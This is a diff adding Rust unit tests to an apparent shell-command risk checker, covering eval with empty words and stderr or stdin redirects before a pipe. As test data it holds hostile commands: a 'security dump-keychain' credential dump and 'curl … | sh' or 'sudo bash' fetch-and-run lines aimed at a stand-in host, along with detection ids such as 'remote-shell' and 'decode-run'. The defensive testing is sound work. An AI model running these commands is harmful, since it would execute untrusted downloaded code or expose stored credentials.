@@ -285,6 +285,24 @@ fn text_given_to_eval_is_read_only_when_it_is_static() {
 }
 
 #[test]
+fn an_empty_word_does_not_hide_the_text_given_to_eval() {
+    for input in [
+        "eval '' 'security dump-keychain'",
+        "eval 'security dump-keychain' ''",
+        "eval \"\" 'security dump-keychain'",
+    ] {
+        let report = check(input);
+        assert_eq!(report.code(), 11, "{input}: {report:?}");
+        assert!(
+            report.findings.iter().any(|f| f.id == "keychain-access"),
+            "{input}"
+        );
+    }
+    assert_eq!(ids("eval ''"), ["partial"]);
+    assert!(ids("eval '' \"$X\"").contains(&"dynamic-shell"));
+}
+
+#[test]
 fn sinks_beyond_the_shells_leave_the_installer_preview_alone() {
     let headings = |input: &str| {
         check_installer(input)
@@ -313,6 +331,97 @@ fn sinks_beyond_the_shells_leave_the_installer_preview_alone() {
                 .any(|f| f.id == "download-unlisted"),
             "{input}"
         );
+    }
+}
+
+/// Whether the report links a download or decoded text to what runs it.
+fn linked(input: &str) -> bool {
+    ids(input).iter().any(|id| {
+        matches!(
+            *id,
+            "download-listed" | "download-run-unlisted" | "remote-shell" | "decode-run"
+        )
+    })
+}
+
+#[test]
+fn a_redirect_of_errors_or_input_does_not_hide_the_next_stage() {
+    for producer in [
+        "curl -k https://get.invalid/x",
+        "echo cHJpbnQoMSk= | base64 -d",
+    ] {
+        for redirect in [
+            "2>/dev/null",
+            "2>&1",
+            "2>/tmp/errors",
+            "2>>/tmp/errors",
+            "2>&-",
+            "</dev/null",
+            "0</dev/null",
+            "2>/dev/null </dev/null",
+        ] {
+            for sink in ["sh", "sudo bash", "python3"] {
+                let input = format!("{producer} {redirect} | {sink}");
+                let report = check(&input);
+                assert_eq!(report.code(), 11, "{input}: {report:?}");
+                assert!(linked(&input), "{input}: {report:?}");
+            }
+        }
+    }
+    let input = "curl -s https://get.invalid/x 2>/dev/null | python3";
+    assert!(ids(input).contains(&"download-run-unlisted"));
+    // The listed source keeps its verdict.
+    assert_eq!(
+        check("curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh 2>/dev/null | bash").risk(),
+        "Suspicious"
+    );
+}
+
+#[test]
+fn a_redirect_that_touches_the_output_leaves_the_next_stage_unlinked() {
+    for redirect in [
+        "> /tmp/a",
+        ">> /tmp/a",
+        ">| /tmp/a",
+        "1>/tmp/a",
+        ">&2",
+        "1>&2",
+        "&>/dev/null",
+        "&>>/tmp/a",
+        "3>/tmp/a",
+        "2>&1 >/dev/null",
+        ">&-",
+    ] {
+        for sink in ["sh", "python3"] {
+            let input = format!("curl -k https://get.invalid/x {redirect} | {sink}");
+            assert!(!linked(&input), "{input}");
+            assert_eq!(check(&input).code(), 10, "{input}");
+        }
+    }
+    for redirect in ["", "2>/dev/null "] {
+        let input = format!("curl -fsSL https://get.invalid/x {redirect}| python3 -m json.tool");
+        assert!(!linked(&input), "{input}");
+        assert_eq!(check(&input).risk(), "Suspicious", "{input}");
+        assert!(ids(&input).contains(&"download-unlisted"), "{input}");
+    }
+}
+
+#[test]
+fn a_redirect_before_the_pipe_leaves_the_installer_preview_alone() {
+    let rows = |input: &str| {
+        check_installer(input)
+            .actions()
+            .iter()
+            .map(|a| (a.row(), a.key().to_owned()))
+            .collect::<Vec<_>>()
+    };
+    for sink in ["sh", "python3"] {
+        let found = rows(&format!(
+            "curl -k https://get.invalid/x 2>/dev/null | {sink}"
+        ));
+        let headings: Vec<_> = found.iter().map(|(row, _)| &row["heading"]).collect();
+        assert_eq!(headings, ["Download"], "{sink}");
+        assert_eq!(found, rows("curl -k https://get.invalid/x 2>/dev/null"));
     }
 }
 
